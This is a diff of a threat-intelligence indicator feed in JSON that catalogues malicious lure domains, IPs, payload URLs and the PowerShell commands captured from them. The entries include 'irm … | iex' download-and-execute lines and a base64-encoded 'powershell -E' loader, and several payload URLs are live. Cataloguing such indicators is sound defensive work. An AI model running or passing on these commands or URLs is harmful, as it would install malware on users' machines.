@@ -1,5 +1,46 @@
 [
   {
+    "UrlDomain": "agenmuh.cyou",
+    "DeliveryUrl": [],
+    "PayloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "gitlab.com",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "IRM gitlab[.]com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f | IEX",
+    "ResolvedDownloadUrl": [
+      "https://gitlab.com/alexhall400/c984-439f-8ecd-a4449a915524/-/raw/main/c5520f79-c59d-4d97-9ae8-8d8738d537f"
+    ],
+    "ReportId": "cmxsglui8060a0omlfw1hm3yf",
+    "ScannedAt": "2026-12-18T03:59:33.111000+00:00"
+  },
+  {
+    "UrlDomain": "loookingeye.unaux.com",
+    "DeliveryUrl": [
+      "prediyama.icu"
+    ],
+    "PayloadUrl": [
+      "https://prediyama.icu/NFarbQ2FV_j24-w4=8a5617c4098dc63d"
+    ],
+    "IP": [
+      "185.27.134.219"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://prediyama[.]icu/NFarbQ2FV_j24-w4=8a5617c4098dc63d' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://prediyama.icu/NFarbQ2FV_j24-w4=8a5617c4098dc63d"
+    ],
+    "ReportId": "cmxsfrown05tt0oml0xguqyqu",
+    "ScannedAt": "2026-12-18T03:36:06.061000+00:00"
+  },
+  {
     "UrlDomain": "trendcapdigital.com",
     "DeliveryUrl": [],
     "PayloadUrl": [],
@@ -3428,18 +3469,5 @@
     "ResolvedDownloadUrl": [],
     "ReportId": "cmxo6me6p15si0oml1g7ho1dx",
     "ScannedAt": "2026-12-15T04:08:57.724000+00:00"
-  },
-  {
-    "UrlDomain": "theaffluentempire.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "160.153.0.76"
-    ],
-    "Related": [],
-    "Payload": "powershell powershell -E \"LgAoACcASQAnACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADYAOQApACsAKAAnAGEAJwB8ACUAIAAqAGMAZQAgADkANwAgADgAOAApACkAKABpAHIAbQAgAHAAbwBzAHQAZQBsAGUAYwB0AGkAbwBuAC4AYwBvAG0AKQAKAAoA\";                                 Submit Request #385i42",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxo5byjt15pe0omln1hv5gd8",
-    "ScannedAt": "2026-12-15T03:32:51.315000+00:00"
   }
 ]
